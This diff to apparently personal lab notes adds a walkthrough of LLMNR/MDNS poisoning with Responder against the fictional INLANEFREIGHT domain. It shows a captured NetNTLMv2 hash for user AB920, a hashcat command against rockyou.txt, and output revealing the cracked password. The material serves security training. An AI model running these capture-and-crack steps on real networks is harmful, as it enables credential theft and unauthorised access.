@@ -154,24 +154,78 @@ sudo responder -I ens224
 [*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
 [*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
 [*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
-[*] [LLMNR]  Poisoned answer sent to 172.16.7.3 for name INLANEFRIGHT
-[*] [MDNS] Poisoned answer sent to 172.16.7.3      for name INLANEFRIGHT.LOCAL
-[*] Skipping previously captured hash for INLANEFREIGHT\AB920
 [+] Exiting...
+
+```
+
+```
+cat /usr/share/responder/logs/*.txt
+AB920::INLANEFREIGHT:0c6498a2a4acd121:FC356D6ADC6D88DF90AC4AE7C5A81948:010100000000000080807217BC4DD80128BCE65BE5F2DD84000000000200080036004A004500310001001E00570049004E002D00500049004D003500300048005300500046004A00530004003400570049004E002D00500049004D003500300048005300500046004A0053002E0036004A00450031002E004C004F00430041004C000300140036004A00450031002E004C004F00430041004C000500140036004A00450031002E004C004F00430041004C000700080080807217BC4DD80106000400020000000800300030000000000000000000000000200000C2EF82380450C5C35E0A85FDD7EC2C1B4D7467DB93379E10636AA575B9984C570A0010000000000000000000000000000000000009002E0063006900660073002F0049004E004C0041004E0045004600520049004700480054002E004C004F00430041004C00000000000000000000000000
+
+```
+
+cracking the hash:
+
+```
+hashcat -m 5600 ab920.hash /usr/share/wordlists/rockyou.txt 
+hashcat (v7.1.2) starting
+
+OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-Intel(R) Core(TM) i5-10310U CPU @ 1.70GHz, 1469/2939 MB (512 MB allocatable), 2MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory allocated for this attack: 512 MB (1648 MB free)
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344385
+* Bytes.....: 139921507
+* Keyspace..: 14344385
+
+AB920::INLANEFREIGHT:7c276091d2b30628:f4840f0379aa7fa7046d3404c973de79:010100000000000080807217bc4dd801ffa5a218758f4c02000000000200080036004a004500310001001e00570049004e002d00500049004d003500300048005300500046004a00530004003400570049004e002d00500049004d003500300048005300500046004a0053002e0036004a00450031002e004c004f00430041004c000300140036004a00450031002e004c004f00430041004c000500140036004a00450031002e004c004f00430041004c000700080080807217bc4dd80106000400020000000800300030000000000000000000000000200000c2ef82380450c5c35e0a85fdd7ec2c1b4d7467db93379e10636aa575b9984c570a0010000000000000000000000000000000000009002e0063006900660073002f0049004e004c0041004e0045004600520049004700480054002e004c004f00430041004c00000000000000000000000000:weasal
+                                                          
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 5600 (NetNTLMv2)
+Hash.Target......: AB920::INLANEFREIGHT:7c276091d2b30628:f4840f0379aa7...000000
+Time.Started.....: Mon Nov 30 08:16:46 2026 (0 secs)
+Time.Estimated...: Mon Nov 30 08:16:46 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:   525.9 kH/s (3.23ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 290816/14344385 (2.03%)
+Rejected.........: 0/290816 (0.00%)
+Restore.Point....: 288768/14344385 (2.01%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: winers -> temyong
+Hardware.Mon.#01.: Util: 47%
+
+Started: Mon Nov 30 08:16:41 2026
+Stopped: Mon Nov 30 08:16:47 2026
 
 ```
